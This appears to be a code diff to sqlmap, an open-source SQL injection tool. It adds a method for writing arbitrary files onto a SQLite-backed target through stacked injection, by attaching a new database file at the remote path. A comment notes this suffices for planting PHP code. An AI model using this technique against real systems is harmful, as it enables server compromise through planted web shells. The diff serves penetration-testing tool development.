@@ -1,11 +1,14 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
+from lib.core.common import randomStr
 from lib.core.common import singleTimeWarnMessage
+from lib.core.convert import encodeHex
+from lib.core.data import conf
 from lib.core.data import kb
 from lib.core.data import logger
 from lib.core.decorators import cachedmethod
@@ -58,9 +61,9 @@ class Filesystem(GenericFilesystem):
         fcEncodedStrLen = len(fcEncodedStr)
 
         if kb.injection.place == PLACE.GET and fcEncodedStrLen > 8000:
-            warnMsg = "the injection is on a GET parameter and the file "
-            warnMsg += "to be written hexadecimal value is %d " % fcEncodedStrLen
-            warnMsg += "bytes, this might cause errors in the file "
+            warnMsg = "as the injection is on a GET parameter and the file "
+            warnMsg += "to be written is %d bytes long (hex-encoded), " % fcEncodedStrLen
+            warnMsg += "this might cause errors in the file "
             warnMsg += "writing process"
             logger.warning(warnMsg)
 
@@ -73,17 +76,55 @@ class Filesystem(GenericFilesystem):
         if self._checkFunction("unhex"):
             content = "unhex('%s')" % fcEncodedStr
         else:
-            warnMsg = "back-end DBMS does not have the 'unhex' function "
+            warnMsg = "the back-end DBMS does not have the 'unhex' function "
             warnMsg += "(SQLite >= 3.41.0); the file will be written from a "
             warnMsg += "textual value and non-ASCII bytes may get corrupted"
             singleTimeWarnMessage(warnMsg)
 
             with open(localFile, "rb") as f:
-                content = "'%s'" % f.read().decode("latin-1")
+                content = "'%s'" % f.read().decode("latin-1").replace("'", "''")
 
         inject.getValue("writefile('%s',%s)" % (remoteFile, content), expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
 
         return self.askCheckWrittenFile(localFile, remoteFile, forceCheck)
 
     def stackedWriteFile(self, localFile, remoteFile, fileType, forceCheck=False):
-        return self.nonStackedWriteFile(localFile, remoteFile, fileType, forceCheck)
+        if self._checkFunction("writefile"):
+            return self.nonStackedWriteFile(localFile, remoteFile, fileType, forceCheck)
+
+        with open(localFile, "rb") as f:
+            content = f.read()
+
+        # NOTE: content has to fit into one page as otherwise SQLite splits it
+        pageSize = 4096
+        while pageSize < len(content) + 256:
+            pageSize *= 2
+
+        if pageSize > 65536:
+            errMsg = "on SQLite it is not possible to write files larger than 65280 bytes "
+            errMsg += "without the 'fileio' extension function 'writefile'"
+            raise SqlmapUnsupportedFeatureException(errMsg)
+
+        warnMsg = "function 'writefile' is not available. Going to write a new SQLite "
+        warnMsg += "database file having the content of the local file inside, which is "
+        warnMsg += "enough for (e.g.) PHP code as everything around it is ignored"
+        logger.warning(warnMsg)
+
+        db, table = randomStr(lowercase=True), randomStr(lowercase=True)
+
+        statements = (
+            "ATTACH DATABASE '%s' AS %s" % (remoteFile, db),
+            "PRAGMA %s.page_size=%d" % (db, pageSize),
+            "CREATE TABLE %s.%s(%s BLOB)" % (db, table, self.tblField),
+            "INSERT INTO %s.%s VALUES(X'%s')" % (db, table, encodeHex(content, binary=False)),
+            "DETACH DATABASE %s" % db
+        )
+
+        # NOTE: everything has to be in one request, as ATTACH lasts only as long as the connection
+        for query in (statements if conf.direct else (';'.join(statements),)):
+            inject.goStacked(query)
+
+        infoMsg = "the file '%s' should be written now, although that cannot be confirmed" % remoteFile
+        logger.info(infoMsg)
+
+        return True
